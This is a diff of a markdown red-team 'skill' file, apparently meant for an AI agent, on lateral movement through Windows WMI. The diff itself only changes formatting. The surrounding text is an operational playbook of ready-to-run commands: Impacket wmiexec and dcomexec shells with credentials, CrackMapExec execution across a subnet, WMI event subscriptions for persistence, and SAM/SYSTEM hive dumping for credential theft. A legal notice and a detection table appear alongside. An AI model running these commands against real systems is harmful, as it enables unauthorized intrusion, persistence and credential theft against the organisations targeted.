@@ -37,13 +37,11 @@ mitre_attack:
 
 Before concluding a path is impossible, search first: web search, writeups, PoC/exploit repos, CVE/NVD, vendor docs — and your own knowledge of the technology. Record what you searched and what you found; only then may a hypothesis be deferred or killed..
 
-
 > **Legal Notice:** This skill is for authorized security testing and educational purposes only. Unauthorized use against systems you do not own or have written permission to test is illegal and may violate computer fraud laws.
 
 ## Overview
 
 WMI (Windows Management Instrumentation) is a legitimate Windows administration framework that red teams abuse for lateral movement because it provides remote command execution without deploying additional services or leaving obvious artifacts like PsExec. Impacket's wmiexec.py creates a semi-interactive shell over WMI by executing commands through Win32_Process.Create and reading output via temporary files on ADMIN$ share. Unlike PsExec, WMIExec does not install a service on the target, making it stealthier and less likely to trigger security alerts. WMI-based lateral movement maps to MITRE ATT&CK T1047 (Windows Management Instrumentation) and is used by threat actors including APT29, APT32, and Lazarus Group.
-
 
 ## When to Use
 
@@ -79,7 +77,9 @@ WMI (Windows Management Instrumentation) is a legitimate Windows administration 
 ## Workflow
 
 ### Phase 1: WMIExec with Impacket
+
 1. Execute a semi-interactive shell with credentials:
+
    ```bash
    # With cleartext password
    wmiexec.py domain.local/admin:'Password123'@10.10.10.50
@@ -94,7 +94,9 @@ WMI (Windows Management Instrumentation) is a legitimate Windows administration 
    # Execute specific command (non-interactive)
    wmiexec.py domain.local/admin:'Password123'@10.10.10.50 "ipconfig /all"
    ```
+
 2. Execute commands without output file (stealthier using DCOM):
+
    ```bash
    # Using dcomexec.py as alternative (MMC20.Application DCOM object)
    dcomexec.py -object MMC20 domain.local/admin:'Password123'@10.10.10.50
@@ -104,7 +106,9 @@ WMI (Windows Management Instrumentation) is a legitimate Windows administration 
    ```
 
 ### Phase 2: CrackMapExec Multi-Target Execution
+
 1. Execute commands across multiple targets:
+
    ```bash
    # Execute single command on subnet
    crackmapexec wmi 10.10.10.0/24 -u admin -p 'Password123' -x "whoami"
@@ -120,7 +124,9 @@ WMI (Windows Management Instrumentation) is a legitimate Windows administration 
    ```
 
 ### Phase 3: Native WMI Commands (Windows)
+
 1. Execute remote commands using built-in Windows WMI tools:
+
    ```powershell
    # Using wmic.exe (deprecated but still available)
    wmic /node:10.10.10.50 /user:domain\admin /password:Password123 process call create "cmd.exe /c whoami > C:\temp\out.txt"
@@ -135,7 +141,9 @@ WMI (Windows Management Instrumentation) is a legitimate Windows administration 
    Invoke-CimMethod -CimSession $session -ClassName Win32_Process `
      -MethodName Create -Arguments @{CommandLine="cmd.exe /c whoami"}
    ```
+
 2. Fileless PowerShell execution via WMI:
+
    ```powershell
    # Execute encoded PowerShell command remotely
    $cmd = [Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes('Get-Process | Out-File C:\temp\procs.txt'))
@@ -144,7 +152,9 @@ WMI (Windows Management Instrumentation) is a legitimate Windows administration 
    ```
 
 ### Phase 4: WMI-Based Persistence
+
 1. Create WMI event subscriptions for persistence:
+
    ```powershell
    # Create WMI event subscription (command runs on every logon)
    $filter = Set-WmiInstance -Namespace "root\subscription" -Class __EventFilter `
@@ -159,7 +169,9 @@ WMI (Windows Management Instrumentation) is a legitimate Windows administration 
    ```
 
 ### Phase 5: Chaining with Credential Harvesting
+
 1. Use WMI for remote credential extraction:
+
    ```bash
    # Dump SAM hashes via WMI + reg save
    wmiexec.py domain.local/admin:'Password123'@10.10.10.50 "reg save HKLM\SAM C:\temp\sam && reg save HKLM\SYSTEM C:\temp\system"
@@ -176,7 +188,7 @@ WMI (Windows Management Instrumentation) is a legitimate Windows administration 
 ## Tools and Resources
 
 | Tool | Purpose | Platform |
-|------|---------|----------|
+| ------ | --------- | ---------- |
 | wmiexec.py | Semi-interactive WMI shell (Impacket) | Linux (Python) |
 | dcomexec.py | DCOM-based remote execution (Impacket) | Linux (Python) |
 | CrackMapExec | Multi-target WMI execution | Linux (Python) |
@@ -187,7 +199,7 @@ WMI (Windows Management Instrumentation) is a legitimate Windows administration 
 ## WMI Execution Methods Comparison
 
 | Method | Service Created | Output Method | Stealth Level |
-|--------|----------------|---------------|---------------|
+| -------- | ---------------- | --------------- | --------------- |
 | wmiexec.py | No | Temp file on ADMIN$ | Medium |
 | dcomexec.py | No | Temp file on ADMIN$ | Medium-High |
 | wmic.exe | No | None (blind) or redirect | Medium |
@@ -197,7 +209,7 @@ WMI (Windows Management Instrumentation) is a legitimate Windows administration 
 ## Detection Signatures
 
 | Indicator | Detection Method |
-|-----------|-----------------|
+| ----------- | ----------------- |
 | Win32_Process.Create WMI calls | Event 4688 (process creation) with WMI parent process |
 | WMI temporary output files on ADMIN$ | File monitoring on ADMIN$ share for temp files |
 | Remote WMI connections (DCOM/135) | Network monitoring for DCOM traffic to workstations |
